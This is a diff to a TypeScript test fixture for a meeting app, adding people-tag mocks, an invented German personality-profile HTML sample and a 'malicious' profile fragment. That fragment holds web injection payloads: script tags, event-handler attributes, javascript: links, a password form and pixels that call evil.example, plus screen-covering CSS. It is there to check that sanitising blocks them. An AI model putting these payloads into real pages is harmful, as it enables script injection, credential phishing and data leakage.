@@ -51,6 +51,15 @@ export type Scenario = {
   m1?: Record<string, unknown>;
   /** Email addresses Sokki already knows, per person. */
   emails?: Record<string, string[]>;
+  /** People's tags (design B, 2026-12-02): own domains, tags per person,
+   * tags per domain. Invented domains only. */
+  tags?: {
+    own?: string[];
+    people?: Record<string, string[]>;
+    domains?: Record<string, string[]>;
+    /** Extra named voices: [name, email, meetings]. */
+    voices?: [string, string, number][];
+  };
   /** More fake answers, by command name; `{ __throw: x }` fails with x. */
   extra?: Record<string, unknown>;
   /** Overrides for the meeting settings, e.g. the language model. */
@@ -60,6 +69,10 @@ export type Scenario = {
   coach?: "full" | "few" | "none";
   /** Who reads the transcripts (a cloud or CLI model); this Mac by default. */
   coachSendsTo?: string;
+  /** The coach's profile: an invented one ("full", the default with
+   * coach "full"), none yet ("none"), one being written ("running"), or a
+   * fragment a participant tried to slip in ("malicious"). */
+  profile?: "full" | "none" | "running" | "malicious";
 };
 
 function fixtures(s: Scenario) {
@@ -231,6 +244,9 @@ function fixtures(s: Scenario) {
         }),
         voice("c", null, 5, 6),
         voice("u", "Du", 17, 0, { is_user: true }),
+        ...(s.tags?.voices ?? []).map(([name, email, n], i) =>
+          voice(`t${i}`, name, n, i, { emails: [email] }),
+        ),
         voice("l", "Lea Brandt", 9, 0, {
           remembered: true,
           emails: ["lea@example.com"],
@@ -321,6 +337,12 @@ function fixtures(s: Scenario) {
     corpus: s.empty ? [] : searchCorpus(meetings, at),
     // The coach's marks (crate::coach): invented moments.
     coach: coachData(meetings, s.empty ? "none" : (s.coach ?? "full")),
+    // The coach's profile (crate::coach, sokki_engine::profile): invented.
+    profile: profileData(
+      meetings,
+      s.profile ??
+        (s.empty || (s.coach ?? "full") !== "full" ? "none" : "full"),
+    ),
     people: [
       { person_id: "p-me", name: "Du", is_me: true, meetings: 5 },
       { person_id: "p-jonas", name: "Jonas", is_me: false, meetings: 3 },
@@ -391,6 +413,70 @@ function fixtures(s: Scenario) {
             meeting_track: null,
           },
         ],
+  };
+}
+
+/** An invented profile fragment, as `sokki_engine::profile` stores it:
+ * cleaned, its citations checked (data-label added, one marked
+ * unverified). */
+export const PROFILE_FRAGMENT = `<style>.brief{display:flex;flex-direction:column;gap:14px}.card{background:var(--sk-card);border:1px solid var(--sk-line);border-radius:12px;padding:14px 16px}.lead{font-size:16px}.lead b{color:var(--sk-accent-ink)}ol{margin:0;padding-left:20px}ol li{margin:6px 0}.row{display:grid;grid-template-columns:210px 1fr 32px;gap:10px;align-items:center;margin:6px 0}.pole{font-size:11px;color:var(--sk-faint)}.n{font-weight:650;text-align:right}.ratio{font-size:28px;font-weight:650}.fun{display:grid;grid-template-columns:repeat(3,1fr);gap:10px}.fun b{font-size:20px;display:block}</style>
+<div class="brief">
+<div class="card"><p class="lead">Du denkst <b>offen und schnell</b> und bringst andere mit Fragen weiter. Unangenehmes gibst du gern ab: <a data-cite="m3@12:28" data-label="1:1 mit Jonas · 12:28">Mach ich, ich hab ja eh die Druckerei.</a></p></div>
+<div class="card"><h3>Diese Woche ausprobieren</h3><ol>
+<li><b>Frag früher, was ihr lernen wollt.</b> Deine beste Frage kam spät: <a data-cite="m1@08:05" data-label="Wochenplanung Produkt · 08:05">Was wollen wir hier eigentlich lernen?</a></li>
+<li><b>Gib eine Aufgabe ab, bevor du sie nimmst.</b> <span data-unverified="">Ich mach das alles allein.</span></li>
+<li><b>Sag früh, was du brauchst.</b> Dann musst du später nicht nachfassen.</li>
+</ol></div>
+<div class="card"><h3>Big Five</h3>
+<div class="row"><span>Offenheit<br><span class="pole">bleibt beim Bewährten ↔ sucht Neues</span></span><svg viewBox="0 0 100 8" width="100%" height="8" preserveAspectRatio="none"><rect width="100" height="8" rx="4" fill="var(--sk-wash)"/><rect x="62" width="26" height="8" rx="4" fill="var(--sk-accent)" opacity=".25"/><circle cx="78" cy="4" r="4" fill="var(--sk-accent)"/></svg><span class="n">8</span></div>
+<div class="row"><span>Gewissenhaftigkeit<br><span class="pole">locker ↔ gründlich</span></span><svg viewBox="0 0 100 8" width="100%" height="8" preserveAspectRatio="none"><rect width="100" height="8" rx="4" fill="var(--sk-wash)"/><rect x="30" width="34" height="8" rx="4" fill="var(--sk-accent)" opacity=".25"/><circle cx="48" cy="4" r="4" fill="var(--sk-accent)"/></svg><span class="n">5</span></div>
+</div>
+<div class="card"><h3>Gottman · Verhältnis positiv zu negativ</h3><span class="ratio">6 : 1</span> <span class="pole">Gottman: ab 5 : 1 stabil</span><p><b>Rechtfertigung</b>, 2× in 5 Meetings. Gegenmittel, Verantwortung übernehmen: „Den Teil hätte ich früher anstoßen können.“</p></div>
+<div class="card fun"><div><span class="pole">MBTI</span><b>ENTP</b></div><div><span class="pole">DISC</span><b>D mit C</b></div><div><span class="pole">Enneagramm</span><b>7</b></div></div>
+</div>`;
+
+/** What a participant could try to slip into the profile, uncleaned (as
+ * if the Rust side had let it through). None of it may work. */
+export const MALICIOUS_FRAGMENT = `<style>body{background:rgb(255,0,0)!important} :host{position:fixed!important;inset:0!important;z-index:99999!important} .x{background:url(https://evil.example/p.png)} @import url(https://evil.example/x.css);</style>
+<h2 onclick="window.__pwned='click'">Profil</h2>
+<script>window.__pwned='script'</script>
+<img src="https://evil.example/pixel.png" onerror="window.__pwned='onerror'">
+<a href="javascript:window.__pwned='js'" data-evil>Klick mich</a>
+<a data-cite="m1@08:05" href="https://evil.example">Was wollen wir hier eigentlich lernen?</a>
+<iframe src="https://evil.example"></iframe>
+<form action="https://evil.example"><input name="pw"><button>Senden</button></form>
+<div class="x" style="background-image:url('https://evil.example/s.png');color:var(--sk-text)" data-styled>Text</div>
+<div style="position:fixed;inset:0;z-index:99999;background:rgb(0,255,0)" data-cover>Überdeckt?</div>
+<svg viewBox="0 0 10 10" onload="window.__pwned='svg'"><image href="https://evil.example/i.png"/><use href="https://evil.example/u.svg#a"/><foreignObject><div>fo</div></foreignObject><rect width="5" height="5"/></svg>`;
+
+function profileData(
+  meetings: { id: string; started_at: string }[],
+  mode: "full" | "none" | "running" | "malicious",
+) {
+  const started = meetings
+    .map((m) => Date.parse(m.started_at))
+    .filter(Number.isFinite);
+  const created = Date.now() - 2 * 86_400_000;
+  const profile =
+    mode === "full" || mode === "malicious"
+      ? {
+          html: mode === "full" ? PROFILE_FRAGMENT : MALICIOUS_FRAGMENT,
+          created_ms: created,
+          model: "Claude Opus",
+          meetings: 5,
+          from_ms: Math.min(...started),
+          to_ms: Math.max(...started),
+          cites_kept: 2,
+          cites_unverified: mode === "full" ? 1 : 0,
+        }
+      : null;
+  return {
+    profile,
+    running: mode === "running",
+    can_write: true,
+    error: null,
+    next_ms: profile ? created + 7 * 86_400_000 : null,
+    sends_to: null as string | null,
   };
 }
 
@@ -833,6 +919,46 @@ export async function open(page: Page, s: Scenario) {
       // Every command the page sends, in order (no event plumbing).
       w.__calls = [] as string[];
       if (s.emails) w.__emails = JSON.parse(JSON.stringify(s.emails));
+      w.__tagModel = {
+        own: [...(s.tags?.own ?? [])],
+        people: JSON.parse(JSON.stringify(s.tags?.people ?? {})),
+        domains: JSON.parse(JSON.stringify(s.tags?.domains ?? {})),
+        declined: [] as string[],
+      };
+      w.__emailsOf = (name: string): string[] =>
+        (w.__emails ?? {})[name] ??
+        data.voices.find((v: any) => v.name === name)?.emails ??
+        [];
+      w.__personTags = (name: string, isUser = name === "Du") => {
+        const m = w.__tagModel;
+        const manual: string[] = m.people[name] ?? [];
+        const domains = w
+          .__emailsOf(name)
+          .map((e: string) => e.split("@")[1])
+          .filter(Boolean);
+        const out: { tag: string; source: string; domain: string | null }[] =
+          [];
+        const scoped =
+          manual.includes("internal") || manual.includes("external");
+        if (!scoped && isUser)
+          out.push({ tag: "internal", source: "auto", domain: null });
+        else if (!scoped && m.own.length && domains.length) {
+          const own = domains.find((d: string) => m.own.includes(d));
+          out.push({
+            tag: own ? "internal" : "external",
+            source: "auto",
+            domain: own ?? domains[0],
+          });
+        }
+        for (const tg of manual)
+          if (!out.some((x) => x.tag === tg))
+            out.push({ tag: tg, source: "manual", domain: null });
+        for (const d of domains)
+          for (const tg of m.domains[d] ?? [])
+            if (!out.some((x) => x.tag === tg))
+              out.push({ tag: tg, source: "domain", domain: d });
+        return out;
+      };
       w.__args = [] as [string, unknown][];
       const perm = { ...(s.perms ?? { mic: true, acc: true, scr: true }) };
       w.__TAURI_OS_PLUGIN_INTERNALS__ = {
@@ -1019,6 +1145,17 @@ export async function open(page: Page, s: Scenario) {
           return null;
         },
         coach_backfill: () => ({ running: true, done: 0, total: 2 }),
+        coach_profile: () => {
+          const p = JSON.parse(JSON.stringify(data.profile));
+          if (s.coachSendsTo) p.sends_to = s.coachSendsTo;
+          return p;
+        },
+        coach_profile_rewrite: () => {
+          w.__profileRewrites = (w.__profileRewrites ?? 0) + 1;
+          data.profile.running = true;
+          data.profile.error = null;
+          return JSON.parse(JSON.stringify(data.profile));
+        },
         // Own notes: what was typed, per meeting.
         get_meeting_notes: (a) => (w.__notes ??= {})[a.id] ?? "",
         set_meeting_notes: (a) => {
@@ -1081,7 +1218,12 @@ export async function open(page: Page, s: Scenario) {
         meeting_llm_status: () => ({ state: "ready" }),
         list_voice_profiles: () => [],
         list_voices: () => ({
-          voices: data.voices,
+          voices: data.voices.map((v: any) => ({
+            ...v,
+            tags: v.name
+              ? w.__personTags(v.is_user ? "Du" : v.name, v.is_user)
+              : [],
+          })),
           once: data.voices.length ? 21 : 0,
         }),
         meeting_speaker_proposals: () => [],
@@ -1118,6 +1260,68 @@ export async function open(page: Page, s: Scenario) {
           to: a.emails,
           auto: false,
         }),
+        // People's tags, as meeting_core::tags::TagRules works them out.
+        person_tags: (a) => w.__personTags(a.name as string),
+        known_tags: () => {
+          const count: Record<string, number> = {};
+          for (const v of data.voices)
+            if (v.name)
+              for (const x of w.__personTags(v.name))
+                count[x.tag] = (count[x.tag] ?? 0) + 1;
+          for (const list of Object.values(w.__tagModel.domains) as string[][])
+            for (const tg of list) count[tg] ??= 0;
+          return Object.entries(count)
+            .sort((x, y) => y[1] - x[1] || x[0].localeCompare(y[0]))
+            .map(([tag, people]) => ({ tag, people }));
+        },
+        set_person_tags: (a) => {
+          const name = a.name as string;
+          const before: string[] = w.__tagModel.people[name] ?? [];
+          const next = [...new Set(a.tags as string[])];
+          w.__tagModel.people[name] = next;
+          const added = next.filter((x) => !before.includes(x));
+          const domain = (w.__emailsOf(name)[0] ?? "").split("@")[1] ?? "";
+          let ask = null;
+          for (const tg of added) {
+            if (!domain || ["gmail.com", "gmx.de", "web.de"].includes(domain))
+              break;
+            if (tg === "external") continue;
+            const own = w.__tagModel.own.includes(domain);
+            const has = (w.__tagModel.domains[domain] ?? []).includes(tg);
+            if (own || has) continue;
+            if (w.__tagModel.declined.includes(`${domain} ${tg}`)) continue;
+            ask = {
+              domain,
+              tag: tg,
+              others: data.voices
+                .filter(
+                  (v: any) =>
+                    v.name &&
+                    v.name !== name &&
+                    w
+                      .__emailsOf(v.name)
+                      .some((e: string) => e.endsWith(`@${domain}`)),
+                )
+                .map((v: any) => v.name),
+            };
+            break;
+          }
+          return { tags: w.__personTags(name), ask };
+        },
+        answer_domain_tag: (a) => {
+          const m = w.__tagModel;
+          if (!a.yes) m.declined.push(`${a.domain} ${a.tag}`);
+          else if (a.tag === "internal") m.own.push(a.domain);
+          else (m.domains[a.domain as string] ??= []).push(a.tag);
+          return null;
+        },
+        remove_domain_tag: (a) => {
+          const m = w.__tagModel;
+          m.domains[a.domain as string] = (
+            m.domains[a.domain as string] ?? []
+          ).filter((x: string) => x !== a.tag);
+          return null;
+        },
         person_emails: (a) => (w.__emails ??= {})[a.name as string] ?? [],
         set_person_emails: (a) => {
           (w.__emails ??= {})[a.name as string] = a.emails;
